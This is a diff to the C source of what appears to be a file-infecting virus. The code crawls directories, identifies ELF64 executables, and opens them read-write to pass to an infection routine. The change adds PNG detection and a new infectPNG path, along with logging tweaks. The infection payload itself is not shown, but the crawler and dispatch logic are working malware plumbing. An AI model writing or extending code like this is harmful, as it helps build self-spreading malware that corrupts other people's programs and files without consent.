@@ -4,6 +4,7 @@
 #include "includes/crawler.h"
 #include "includes/lib.h"
 #include "includes/elf.h"
+#include "includes/png.h"
 #include "includes/logger.h"
 
 #include <dirent.h>
@@ -33,6 +34,8 @@ static t_file_type	identify(FILE *stream)
 		if (buff[4] == ELFCLASS64)
 			return (FILE_ELF64);
 	}
+	else if (fn_strcmp(buff, PNG_MAGIC) == 0)
+		return (FILE_PNG);
 	return (FILE_UNKNOWN);
 }
 
@@ -43,7 +46,7 @@ static bool	init_infect(const char *filepath, t_file *file)
 	file->stream = fopen(filepath, "r+");
 	if (!file->stream)
 	{
-		writeLog(craftLog("Failed to open the file %s", filepath), ERROR);
+		writeLog(craftLog("Failed to open the file %s", filepath), LOG_ERROR);
 		return (false);
 	}
 
@@ -70,7 +73,7 @@ void	infect(const char *filepath)
 			file.info = calloc(1, sizeof(t_elf));
 			if (!file.info)
 			{
-				writeLog(craftLog("Failed to allocate memory for t_elf struct"), ERROR);
+				writeLog(craftLog("Failed to allocate memory for %s t_elf struct", filepath), LOG_ERROR);
 				break;
 			}
 			// We will need it later for the injection
@@ -79,8 +82,18 @@ void	infect(const char *filepath)
 			file.filepath = filepath;
 			infectElf(file.stream, &file);
 			break;
+		case FILE_PNG:
+			file.info = calloc(1, sizeof(t_png));
+			if (!file.info)
+			{
+				writeLog(craftLog("Failed to allocate memory for %s t_png struct", filepath), LOG_ERROR);
+				break;
+			}
+			// We will need it later for the injection
+			file.filepath = filepath;
+			infectPNG(&file);
+			break;
 		default:
-			printf("FILE_UNKNOWN\n");
 			break;
 	}
 	if (file.info)
@@ -150,7 +163,7 @@ void	crawl(char *current_location, size_t iteration)
 	dir_ptr = opendir(current_location);
 	if (!dir_ptr)
 	{
-		writeLog(craftLog("Failed to open directory %s", current_location), ERROR);
+		writeLog(craftLog("Failed to open directory %s", current_location), LOG_ERROR);
 		return;
 	}
 
@@ -163,7 +176,7 @@ void	crawl(char *current_location, size_t iteration)
 		new_location = createNextLocation(current_location, de->d_name);
 		if (!new_location)
 		{
-			writeLog(craftLog("Failed to allocated memory for %s/%s", current_location, de->d_name), ERROR);
+			writeLog(craftLog("Failed to allocated memory for %s/%s", current_location, de->d_name), LOG_ERROR);
 			goto epilogue;
 		}
 
